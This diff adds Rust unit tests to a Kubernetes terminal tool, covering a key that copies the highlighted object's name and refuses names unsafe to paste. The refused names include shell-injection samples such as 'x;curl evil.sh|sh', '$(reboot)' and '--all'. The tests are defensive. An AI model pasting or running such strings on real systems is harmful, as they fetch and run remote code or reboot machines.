@@ -8587,4 +8587,365 @@ mod tests {
         press(&mut app, 'j');
         assert!(!screen(80, 24, &app)[21].contains("Sent"));
     }
+
+    // What `Y` asks for.
+    fn named(app: &mut App) -> Option<String> {
+        press(app, 'Y');
+        app.copy_request.take()
+    }
+
+    fn check_named(cases: Vec<(&str, App, Option<&str>)>) {
+        for (place, mut app, want) in cases {
+            assert_eq!(named(&mut app).as_deref(), want, "{place}");
+            assert!(app.status.is_none() && !app.quit, "{place}");
+        }
+    }
+
+    fn at(mut app: App, row: usize) -> App {
+        app.selected = row;
+        app
+    }
+
+    fn on_event() -> App {
+        let mut app = on_services();
+        app.resources.kind = crate::k8s::KindId::Event;
+        app.resources.rows = vec![crate::k8s::TableRow {
+            namespace: Some("lab".into()),
+            name: "crash.18a2f".into(),
+            cells: ["", "Warning", "BackOff", "pod/crash", "Back-off"]
+                .map(String::from)
+                .into(),
+            ..Default::default()
+        }];
+        at(app, 0)
+    }
+
+    fn on_problem(kind: crate::rules::Kind) -> App {
+        let mut app = on_problems();
+        app.problems.findings[1].kind = kind;
+        app.problems.findings[1].name = "second".into();
+        at(app, 1)
+    }
+
+    fn tls_only() -> App {
+        let tls = json!({"apiVersion": "cert-manager.io/v1", "kind": "Certificate",
+            "metadata": {"name": "shop-tls", "namespace": "shop"},
+            "status": {"conditions": [{"type": "Ready", "status": "False"}]}});
+        let list = KindUpdate::Listed(vec![from_value(tls).unwrap()]);
+        on_certificates([pending(&[]), cert_manager(list)])
+    }
+
+    #[test]
+    fn y_copies_the_name_of_the_highlighted_row() {
+        use crate::rules::Kind;
+        let service = format!("{SERVICE}-31");
+        let resources = on_services();
+        check_named(vec![
+            ("Pods", at(on_pods(), 1), Some("web-b695798d4-4jqz9")),
+            ("Problems, a pod", on_problem(Kind::Pod), Some("second")),
+            ("Problems, a node", on_problem(Kind::Node), Some("second")),
+            ("Problems, a Job", on_problem(Kind::Job), Some("second")),
+            ("Problems, an HPA", on_problem(Kind::Hpa), Some("second")),
+            ("Resources", at(resources, 30), Some(&service)),
+            ("Events", on_event(), Some("crash.18a2f")),
+        ]);
+        let mut nodes = on_nodes(vec![kind_node("worker-1"), kind_node("worker-2")]);
+        nodes.selected = 1;
+        assert_eq!(named(&mut nodes).as_deref(), Some("worker-2"));
+        nodes.detail = true;
+        assert_eq!(named(&mut nodes).as_deref(), Some("worker-2"), "its popup");
+        assert!(nodes.detail, "it stays open");
+    }
+
+    #[test]
+    fn y_copies_the_name_of_the_object_of_a_report_row() {
+        let mut opened = on_drain();
+        push(&mut opened, ratatui::crossterm::event::KeyCode::Enter);
+        let pods = crate::app::open_rows(&opened).unwrap().1;
+        let alone = pods.iter().position(|p| p.name == "alone").unwrap();
+        let mut waits = on_requests();
+        select(&mut waits, "waits");
+        let mut approved = on_requests();
+        select(&mut approved, "approved");
+        check_named(vec![
+            ("Drain safety", on_drain(), Some("n1")),
+            ("the pods of a node", at(opened, alone), Some("alone")),
+            ("Capacity", at(on_capacity(), 1), Some("n0")),
+            ("Waste", on_waste(&[], &["orphan"]), Some("orphan")),
+            (
+                "Versions",
+                on_versions(&[("n0", "v1.37.0"), ("n1", "v1.33.2")]),
+                Some("n1"),
+            ),
+            ("a request", waits, Some("waits")),
+            ("a decided request", approved, Some("approved")),
+            ("a certificate", tls_only(), Some("shop-tls")),
+        ]);
+    }
+
+    fn on_request(name: &str, conditions: &[&str]) -> App {
+        let conditions: Vec<_> = conditions
+            .iter()
+            .map(|kind| json!({"type": kind, "status": "True"}))
+            .collect();
+        let csr = from_value(json!({"metadata": {"name": name, "uid": "u"},
+            "spec": {"request": "", "username": "x",
+                "signerName": "kubernetes.io/kube-apiserver-client"},
+            "status": {"conditions": conditions}}))
+        .unwrap();
+        let list = KindUpdate::Listed(vec![crate::k8s::slim_csr(&csr)]);
+        let mut app = on_certificates([csrs(list), not_installed()]);
+        let is_csr = |r: &crate::cert_report::CertRow| r.title().starts_with("CSR");
+        app.selected = app.certificates.iter().position(is_csr).unwrap();
+        app
+    }
+
+    fn on_role(name: &str) -> App {
+        use k8s_openapi::api::rbac::v1::ClusterRole;
+        let role: ClusterRole = from_value(json!({"metadata": {"name": name}})).unwrap();
+        let mut app = connected();
+        app.tab = Tab::Resources;
+        app.resources.kind = crate::k8s::KindId::ClusterRole;
+        app.resources.listed = true;
+        app.resources.rows = vec![crate::k8s::row_of::<crate::k8s::ClusterRoleRow>(&role)];
+        app
+    }
+
+    // The API takes any character but `/` and `%` in the names of requests and roles (tried on
+    // kind-k8rs), so `good` on the screen can be another object than `good`, and a name can be a command.
+    #[test]
+    fn y_refuses_a_name_that_is_not_safe_to_paste() {
+        const ODD: &str = "Not copied: this name is not safe to paste.";
+        const LONG: &str = "Not copied: the name is too long.";
+        let cut = format!("{}🕵\u{200d}♂ and more", "a".repeat(398));
+        for (name, why) in [
+            ("good\u{200b}", ODD),
+            ("good\u{1b}", ODD),
+            ("good\n", ODD),
+            ("\u{1b}", ODD),
+            // To a shell or to kubectl these are more than a name, or another one.
+            ("x;curl evil.sh|sh", ODD),
+            ("$(reboot)", ODD),
+            ("`reboot`", ODD),
+            ("--all", ODD),
+            ("=ls", ODD),
+            ("good ", ODD),
+            (" good", ODD),
+            ("good\u{a0}", ODD),
+            ("good\u{3164}", ODD),
+            ("a*", ODD),
+            ("~root", ODD),
+            ("Good Name", ODD),
+            ("ülke", ODD),
+            (cut.as_str(), LONG),
+        ] {
+            let mut dialog = on_request(name, &[]);
+            crate::app::give_ops(&mut dialog);
+            press(&mut dialog, 'a');
+            dialog.confirm.as_mut().unwrap().stage = confirm::tests::answered(false, "no");
+            for (place, mut app) in [
+                ("waiting", on_request(name, &[])),
+                ("approved", on_request(name, &["Approved"])),
+                ("denied", on_request(name, &["Denied"])),
+                ("role", on_role(name)),
+                ("dialog", dialog),
+            ] {
+                let sent = named(&mut app);
+                let said = app.status.map(|s| s.text);
+                // The row of a role has no more than the cut name, 399 characters here.
+                let why = if place == "role" { ODD } else { why };
+                assert_eq!(
+                    (sent, said.as_deref()),
+                    (None, Some(why)),
+                    "{place}: {name:?}"
+                );
+            }
+        }
+        for name in ["system:node", "k8s.io:a_b@c+d=e,f-G9", "_x"] {
+            assert_eq!(named(&mut on_role(name)).as_deref(), Some(name));
+            assert_eq!(
+                named(&mut on_request(name, &["Denied"])).as_deref(),
+                Some(name)
+            );
+        }
+    }
+
+    #[test]
+    fn y_copies_the_name_of_the_object_of_the_view_that_is_open() {
+        let mut log = on_pod(&THREE, 24);
+        let pod = log.log.as_ref().unwrap().pod.clone();
+        // The rows behind a view can change; the view stays with its object.
+        log.pods.clear();
+        let mut describe = describing(24);
+        describe.pods.clear();
+        let mut yaml = on_yaml(config_doc("one".into()));
+        yaml.pods.clear();
+        check_named(vec![
+            ("log", log, Some(&pod)),
+            ("describe", describe, Some("crash")),
+            ("YAML", yaml, Some("crash")),
+        ]);
+    }
+
+    #[test]
+    fn y_copies_the_object_of_a_dialog_also_when_the_list_behind_it_changes() {
+        use crate::app::{OpenForward, Stage, apply_current_pods, apply_pods};
+        for stage in [|| Stage::Asking, passed] {
+            let mut app = confirm::tests::dialog(stage());
+            app.resources.rows[0].name = "other".into();
+            assert_eq!(named(&mut app).as_deref(), Some("web"));
+            app.resources.rows.clear();
+            assert_eq!(named(&mut app).as_deref(), Some("web"));
+            assert!(app.confirm.is_some_and(|c| c.stage == stage()));
+        }
+        let mut scale = confirm::tests::on_web();
+        press(&mut scale, 's');
+        let id = scale.scale_request.take().unwrap().id;
+        apply_current_pods(&mut scale, id, Err("denied".into()));
+        scale.resources.rows.clear();
+        assert_eq!(named(&mut scale).as_deref(), Some("web"), "scale");
+        let mut stop = on_pods();
+        let pod = json!({"metadata": {"name": "http", "namespace": "lab", "uid": "u"}});
+        apply_pods(
+            &mut stop,
+            KindUpdate::Listed(vec![from_value(pod).unwrap()]),
+        );
+        stop.forwards = vec![OpenForward {
+            id: 7,
+            op: crate::ops::Op::PortForward {
+                namespace: "lab".into(),
+                pod: "http".into(),
+                uid: "u".into(),
+                remote: 80,
+                local: 8080,
+            },
+        }];
+        press(&mut stop, 'w');
+        assert!(crate::app::asked_forward(&stop).is_some());
+        apply_pods(&mut stop, KindUpdate::Listed(vec![]));
+        assert_eq!(named(&mut stop).as_deref(), Some("http"), "forward");
+        for running in [
+            confirm::tests::dialog(Stage::Sending),
+            confirm::tests::drain(
+                Stage::Draining {
+                    at: Default::default(),
+                    stopping: false,
+                },
+                None,
+            ),
+        ] {
+            check_named(vec![("while it runs", running, None)]);
+        }
+    }
+
+    #[test]
+    fn y_copies_nothing_where_no_object_is_selected() {
+        use crate::rules::Kind;
+        let mut help = on_pods();
+        help.help = true;
+        let mut dialog_help = confirm::tests::dialog(passed());
+        dialog_help.help = true;
+        let mut names = on_pods();
+        press(&mut names, 'n');
+        assert!(names.picker.is_some());
+        let mut containers = on_pod(&THREE, 24);
+        press(&mut containers, 'c');
+        assert!(containers.log.as_ref().unwrap().picker.is_some());
+        let mut shell = on_pods();
+        shell.shell_pick = Some(crate::app::ShellPick {
+            namespace: "demo".into(),
+            pod: "api".into(),
+            uid: "u".into(),
+            targets: Vec::new(),
+            at: 0,
+        });
+        let mut early = on_pods();
+        early.overview = None;
+        let mut failed = on_services();
+        failed.resources.error = Some(broken(ApiFailure::Denied, "x"));
+        let mut reading = on_services();
+        reading.resources.listed = false;
+        let mut no_match = on_pods();
+        no_match.filter = "zzz".into();
+        let mut none = on_problem(Kind::Pod);
+        none.problems.findings.clear();
+        let mut unnamed = on_event();
+        unnamed.resources.rows[0].name.clear();
+        let mut pile = on_waste(&[], &["orphan"]);
+        pile.waste[0].name.clear();
+        check_named(vec![
+            ("Overview", seeded(), None),
+            (
+                "the kubeconfig",
+                on_certificates([pending(&[]), not_installed()]),
+                None,
+            ),
+            ("a pile of pods", pile, None),
+            ("no row", no_match, None),
+            ("no finding", none, None),
+            ("before the first load", early, None),
+            ("a failed list", failed, None),
+            ("a list that is read", reading, None),
+            ("a row without a name", unnamed, None),
+            ("the help", help, None),
+            ("the help over a dialog", dialog_help, None),
+            ("namespaces", names, None),
+            ("contexts", clashing(&[]), None),
+            ("containers of a log", containers, None),
+            ("containers of a shell", shell, None),
+        ]);
+    }
+
+    #[test]
+    fn y_copies_the_row_of_the_filtered_and_sorted_table() {
+        use ratatui::crossterm::event::KeyCode::Enter;
+        let mut app = on_pods();
+        app.pods
+            .push(kind_pod("demo", "api-2", "Running", Health::Fine));
+        app.pods[3].restarts = 9;
+        keys(&mut app, "/api");
+        push(&mut app, Enter);
+        assert_eq!(named(&mut app).as_deref(), Some("api"));
+        press(&mut app, 'b');
+        assert_eq!(named(&mut app).as_deref(), Some("api-2"));
+        press(&mut app, 'j');
+        assert_eq!(named(&mut app).as_deref(), Some("api"));
+        let mut nodes = three_nodes("worker-2");
+        push(&mut nodes, Enter);
+        assert_eq!(named(&mut nodes).as_deref(), Some("worker-2"));
+        let mut services = on_services();
+        keys(&mut services, "/-31");
+        push(&mut services, Enter);
+        assert_eq!(named(&mut services), Some(format!("{SERVICE}-31")));
+    }
+
+    #[test]
+    fn y_copies_a_long_name_whole_and_refuses_one_that_may_have_been_cut() {
+        for (length, copies) in [(253, true), (399, true), (400, false), (4097, false)] {
+            let mut app = on_pods();
+            let name = "x".repeat(length);
+            app.pods[0].name = crate::k8s::bounded(&name);
+            let sent = named(&mut app);
+            let said = app.status.map(|s| (s.mark, s.text));
+            if copies {
+                assert_eq!((sent, said), (Some(name), None), "{length}");
+            } else {
+                let why = "Not copied: the name is too long.".to_owned();
+                let mark = Some(crate::k8s::Mark::None);
+                assert_eq!((sent, said), (None, Some((mark, why))), "{length}");
+            }
+        }
+    }
+
+    #[test]
+    fn y_is_text_in_an_input() {
+        let mut filter = typed_filter(Tab::Pods, "a");
+        assert_eq!(named(&mut filter), None);
+        assert_eq!(filter.filter, "aY");
+        let mut typed = confirm::tests::dialog(passed());
+        typed.confirm.as_mut().unwrap().needs_name = true;
+        crate::app::saw_confirm(&mut typed, true);
+        assert_eq!(named(&mut typed), None);
+        assert_eq!(typed.confirm.unwrap().typed, "Y");
+    }
 }
